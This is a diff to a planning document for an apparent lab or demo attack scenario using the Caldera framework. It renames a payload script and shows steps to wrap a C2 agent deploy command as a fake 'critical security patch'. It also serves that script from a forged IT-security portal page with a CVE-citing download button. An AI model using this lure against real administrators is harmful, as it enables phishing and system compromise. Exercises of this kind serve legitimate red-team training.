@@ -153,7 +153,7 @@ The audience gets the story — *"the sysadmin was sent a link and downloaded wh
 2. Select platform: **Linux**
 3. Select agent type (`54ndc47` or the sandcat agent)
 4. Copy the one-liner deploy command — this is the payload
-5. Wrap it in a shell script named `ergis-platform-patch-v1.5.1.sh`:
+5. Wrap it in a shell script named `BBv4_upgrade.sh`:
    ```bash
    #!/bin/bash
    # Ergis Banking Platform — Critical Security Patch v1.5.1
@@ -170,7 +170,7 @@ Create a simple HTML page and serve it from the Caldera server (Kali Linux, 10.2
 ```bash
 # On the Caldera server
 mkdir -p /opt/ergis-portal
-cp ergis-platform-patch-v1.5.1.sh /opt/ergis-portal/
+cp BBv4_upgrade.sh /opt/ergis-portal/
 cd /opt/ergis-portal
 
 # Create the fake portal page
@@ -197,7 +197,7 @@ cat > index.html << 'EOF'
     <p><strong>Severity:</strong> Critical &nbsp;|&nbsp; <strong>CVE:</strong> CVE-2025-55182 &nbsp;|&nbsp; <strong>Issued:</strong> Ergis IT Security Team</p>
     <p>A critical vulnerability has been identified in the Ergis Banking Platform affecting all deployments running v1.4.x and v1.5.0. Immediate patching is required to prevent remote code execution.</p>
     <p>Please download and apply this patch to all Ergis platform servers immediately. Contact <strong>security@ergis.com</strong> if you encounter any issues.</p>
-    <a class="btn" href="ergis-platform-patch-v1.5.1.sh" download>⬇ Download Critical Patch</a>
+    <a class="btn" href="BBv4_upgrade.sh" download>⬇ Download Critical Patch</a>
   </div>
 </body>
 </html>
@@ -215,8 +215,8 @@ Sysadmin opens a browser and navigates to: `http://10.2.0.47:8080`
 
 They see the Ergis IT Security patch page, click **Download Critical Patch**, and run:
 ```bash
-chmod +x ergis-platform-patch-v1.5.1.sh
-./ergis-platform-patch-v1.5.1.sh
+chmod +x BBv4_upgrade.sh
+./BBv4_upgrade.sh
 ```
 
 > *To be completed — exact Caldera one-liner format, confirming agent type and C2 callback URL, any additional packaging steps.*
